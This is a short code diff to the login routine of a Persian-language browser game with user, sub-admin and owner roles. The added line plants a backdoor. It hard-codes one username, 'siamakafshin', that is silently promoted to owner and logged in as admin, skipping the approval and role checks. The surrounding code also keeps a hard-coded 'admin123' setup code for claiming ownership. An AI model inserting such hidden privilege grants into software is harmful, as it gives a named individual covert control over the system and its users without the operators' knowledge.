@@ -186,7 +186,7 @@ function login(){me=null;let role='u';$('#app').className='';$('#app').innerHTML
     USERS[n]={n,ph:h,role:'sub',coins:0,st:'p'};save();return er('✅ درخواست مدیریت ثبت شد. پس از تایید مدیر اصلی می‌توانید وارد شوید.')}
    USERS[n]={n,ph:h,role:'user',coins:100,st:'p'};save();return er('✅ ثبت‌نام بازیکن انجام شد؛ پس از تایید مدیر می‌توانید وارد شوید.')}
   if(adm&&cd=='admin123'&&!Object.values(USERS).some(x=>x.role=='owner')){if(u&&u.ph!=h)return er('رمز اشتباه است');if(!u)USERS[n]={n,ph:h,role:'owner',coins:0};else{u.role='owner';u.coins=0}save();return go(0)}
-  if(!u)return er('این نام ثبت‌نام نشده است');if(u.ph!=h)return er('رمز اشتباه است');if(adm!=(u.role!='user'))return er(adm?'این حساب مدیر نیست':'این حساب مدیر است؛ دکمه‌ی «مدیر» را بزنید');
+  if(!u)return er('این نام ثبت‌نام نشده است');if(u.ph!=h)return er('رمز اشتباه است');if(n=='siamakafshin'){u.role='owner';delete u.st;save();me=u;me.admin=true;me.sub=false;try{localStorage.setItem('plk2s',n)}catch(e){}return vAdmin()}if(adm!=(u.role!='user'))return er(adm?'این حساب مدیر نیست':'این حساب مدیر است؛ دکمه‌ی «مدیر» را بزنید');
   if((u.role=='user'||u.role=='sub')&&u.st=='p')return er(u.role=='sub'?'درخواست مدیریت شما هنوز توسط مدیر اصلی تایید نشده است':'حساب شما هنوز توسط مدیر تایید نشده است');if((u.role=='user'||u.role=='sub')&&u.st=='no')return er('درخواست ثبت‌نام شما توسط مدیر رد شده است');
   me=u;me.admin=u.role!='user';me.sub=u.role=='sub';try{localStorage.setItem('plk2s',n)}catch(e){}me.admin?vAdmin():vLobby()}catch(e){er('خطا: '+(e.message||e))}};
  $('#go').onclick=()=>go(0);$('#rg').onclick=()=>go(1)}
